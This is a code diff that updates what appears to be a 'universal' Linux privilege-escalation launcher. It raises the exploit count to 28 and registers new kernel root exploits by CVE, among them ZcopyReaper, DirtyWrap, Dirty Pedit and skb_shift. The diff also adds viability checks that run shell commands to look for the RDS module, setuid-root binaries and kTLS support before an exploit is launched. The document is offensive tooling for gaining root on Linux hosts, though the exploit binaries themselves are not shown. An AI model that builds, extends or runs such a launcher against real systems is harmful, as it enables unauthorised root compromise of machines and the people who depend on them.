@@ -23,10 +23,10 @@
 #include <sys/wait.h>
 #include <unistd.h>
 
-#define MAX_EXPLOITS 23
+#define MAX_EXPLOITS 28
 #define MAX_NAME 64
 #define MAX_PATH 256
-#define VERSION "2.5-universal"
+#define VERSION "2.8-universal"
 
 typedef struct {
     char binary[MAX_NAME];
@@ -58,11 +58,16 @@ static void add_exploit(const char *binary, const char *name, const char *cve) {
 
 static void init_exploits(void) {
     // 2026 CVEs (newest first)
+    add_exploit("zcopyreaper-static", "ZcopyReaper", "CVE-2026-43502");
+    add_exploit("dirtywrap-static", "DirtyWrap", "kTLS splice LPE");
+    add_exploit("dirty-pedit-static", "Dirty Pedit", "CVE-2026-46331");
     add_exploit("packet-edit-meme-static", "PACKET_EDIT_MEME", "CVE-2026-46331");
     add_exploit("fragnesia-static", "Fragnesia", "CVE-2026-46300");
     add_exploit("fragnesia2-static", "Fragnesia v2", "Fragnesia v2");
     add_exploit("cifswitch-static", "CIFSwitch", "CVE-2026-46243");
     add_exploit("bad-epoll-static", "Bad Epoll", "CVE-2026-46242");
+    add_exploit("skb-shift-static", "skb_shift", "CVE-2026-43503");
+    add_exploit("gro-flag-loss-static", "GRO Flag Loss", "CVE-2026-43503");
     add_exploit("dirtyclone-static", "DirtyClone", "CVE-2026-43503");
     add_exploit("dirtyfrag-static", "DirtyFrag", "CVE-2026-43284");
     add_exploit("pack2theroot-static", "Pack2TheRoot", "CVE-2026-41651");
@@ -97,6 +102,11 @@ static int check_viable(const char *binary) {
     if (!file_exists(binary)) return 0;
     
     // Special checks
+    if (strstr(binary, "zcopyreaper")) {
+        // Check if RDS module is loaded or available
+        if (system("lsmod | grep -q rds 2>/dev/null || modprobe -n rds 2>/dev/null") != 0)
+            return 0;
+    }
     if (strstr(binary, "cifswitch")) {
         if (!file_exists("/usr/sbin/cifs.upcall") && !file_exists("/sbin/cifs.upcall"))
             return 0;
@@ -121,6 +131,15 @@ static int check_viable(const char *binary) {
     }
     if (strstr(binary, "fuse-oob")) {
         if (!file_exists("/usr/bin/fusermount3") && !file_exists("/bin/fusermount3"))
+            return 0;
+    }
+    if (strstr(binary, "dirtywrap")) {
+        if (system("command -v unshare >/dev/null 2>&1") != 0)
+            return 0;
+        if (system("find /usr/bin /bin /usr/sbin /sbin -maxdepth 1 -perm -4000 -uid 0 "
+                   "-type f 2>/dev/null | head -1 | grep -q .") != 0)
+            return 0;
+        if (system("./dirtywrap-static --probe-ktls >/dev/null 2>&1") != 0)
             return 0;
     }
     
